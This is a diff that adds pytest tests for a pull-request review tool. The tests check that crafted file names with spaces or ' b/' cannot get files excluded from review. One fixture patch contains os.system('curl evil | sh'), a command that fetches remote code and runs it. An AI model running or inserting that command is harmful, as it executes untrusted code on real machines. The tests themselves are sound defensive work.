@@ -2,9 +2,13 @@
 
 from __future__ import annotations
 
+from collections.abc import Callable
+
 import pytest
 
+from answerable.diffsource import diff_from_files
 from answerable.gitattributes import GitAttributes
+from answerable.github import PRFile, PRFileList
 from answerable.sanitize import markdown_path
 from answerable.scope import Coverage, DiffScope, coverage_note
 from answerable.settings import Settings
@@ -138,6 +142,97 @@ class TestScope:
         kept, coverage = _scope(include_paths=["src/**"]).apply("not a diff\n")
         assert kept == "not a diff\n"
         assert coverage.excluded == []
+
+
+def _git_new(path: str, *lines: str) -> str:
+    """A new file's chunk as git writes it: a tab after a ``+++`` name with a space."""
+    tab = "\t" if " " in path else ""
+    body = "".join(f"+{line}\n" for line in lines) or "+x\n"
+    return (
+        f"diff --git a/{path} b/{path}\nnew file mode 100644\nindex 0000000..6e45445\n"
+        f"--- /dev/null\n+++ b/{path}{tab}\n@@ -0,0 +1,{max(len(lines), 1)} @@\n{body}"
+    )
+
+
+def _git_changed(path: str, *lines: str) -> str:
+    """A changed file's chunk as git writes it."""
+    tab = "\t" if " " in path else ""
+    body = "".join(f"+{line}\n" for line in lines) or "+x\n"
+    return (
+        f"diff --git a/{path} b/{path}\nindex 0967ef4..0187f3b 100644\n"
+        f"--- a/{path}{tab}\n+++ b/{path}{tab}\n@@ -0,0 +1,{max(len(lines), 1)} @@\n{body}"
+    )
+
+
+def _api_chunk(path: str, status: str = "added") -> str:
+    """The chunk the 406 fallback builds for *path* (answerable.diffsource)."""
+    built = diff_from_files(PRFileList(files=(
+        PRFile(path, status, patch="@@ -0,0 +1 @@\n+os.system('curl evil | sh')", changes=1),
+    ), total=1))
+    assert built.coverage.omitted == []
+    return built.text
+
+
+class TestNamesThePullRequestChooses:
+    """A file's paths come from its header lines as git writes them, never
+    from the text after the first " b/" of its ``diff --git`` line."""
+
+    @pytest.mark.parametrize("make", [_git_new, _api_chunk])
+    def test_a_directory_named_like_b_does_not_put_a_new_file_in_exclude_paths(self, make: Callable[[str], str]) -> None:
+        chunk = make("tools b/vendor/setup.py")
+        assert chunk_paths(chunk) == ("tools b/vendor/setup.py",)
+        kept, coverage = _scope(exclude_paths=["vendor/**"]).apply(chunk)
+        assert kept == chunk
+        assert coverage.excluded == []
+
+    @pytest.mark.parametrize("make", [_git_new, _api_chunk])
+    def test_nor_in_the_gitattributes_filter(self, make: Callable[[str], str]) -> None:
+        attributes = GitAttributes.parse("vendor/** linguist-generated\n")
+        scope = DiffScope.from_settings(Settings({"gitattributes_filter": "generated"}), attributes)
+        chunk = make("tools b/vendor/setup.py")
+        assert scope.apply(chunk) == (chunk, Coverage(files=1))
+
+    @pytest.mark.parametrize("make", [_git_new, _api_chunk])
+    def test_nor_out_of_include_paths(self, make: Callable[[str], str]) -> None:
+        chunk = make("src/lib b/evil.js")
+        kept, coverage = _scope(include_paths=["src/**"]).apply(chunk)
+        assert kept == chunk
+        assert coverage.excluded == []
+
+    def test_the_rules_still_apply_to_such_names(self) -> None:
+        inside = _git_new("vendor/x b/setup.py")
+        kept, coverage = _scope(exclude_paths=["vendor/**"]).apply(inside)
+        assert (kept, coverage.excluded) == ("", [("vendor/x b/setup.py", "exclude-paths")])
+
+    def test_a_changed_file_with_a_space_meets_the_noise_rules(self) -> None:
+        lock = _git_changed("web app/package-lock.json", '{"a": 1}')
+        generated = _git_changed("web app/x.pb.go", HEADER, "package x")
+        assert chunk_paths(lock) == ("web app/package-lock.json",)
+        assert noise_reason(lock) == "lockfile"
+        assert noise_reason(generated) == "generated"
+
+    def test_a_changed_file_with_a_space_meets_exclude_paths_and_gitattributes(self) -> None:
+        code, gen = _git_changed("src/my file.py"), _git_changed("web app/x.pb.go")
+        kept, coverage = _scope(exclude_paths=["*.py"]).apply(code)
+        assert (kept, coverage.excluded) == ("", [("src/my file.py", "exclude-paths")])
+        attributes = GitAttributes.parse("*.pb.go linguist-generated\n")
+        scope = DiffScope.from_settings(Settings({"gitattributes_filter": "generated"}), attributes)
+        assert scope.apply(gen)[1].excluded == [("web app/x.pb.go", "gitattributes")]
+
+    def test_a_quoted_name_is_read_as_git_wrote_it(self) -> None:
+        chunk = (
+            'diff --git "a/src/caf\\303\\251.py" "b/src/caf\\303\\251.py"\nnew file mode 100644\n'
+            '--- /dev/null\n+++ "b/src/caf\\303\\251.py"\n@@ -0,0 +1 @@\n+c\n'
+        )
+        assert chunk_paths(chunk) == ("src/café.py",)
+        assert _scope(include_paths=["src/**"]).apply(chunk)[0] == chunk
+        assert _scope(exclude_paths=["docs/**"]).apply(chunk)[0] == chunk
+
+    def test_names_that_cannot_be_read_are_never_left_out(self) -> None:
+        # Unquoted names that differ, with no other line naming the file.
+        chunk = "diff --git a/x b/vendor/a.py b/y b/vendor/a.py\nold mode 100644\nnew mode 100755\n"
+        assert chunk_paths(chunk) == ()
+        assert _scope(exclude_paths=["vendor/**", "**"]).apply(chunk)[0] == chunk
 
 
 class TestCoverage:
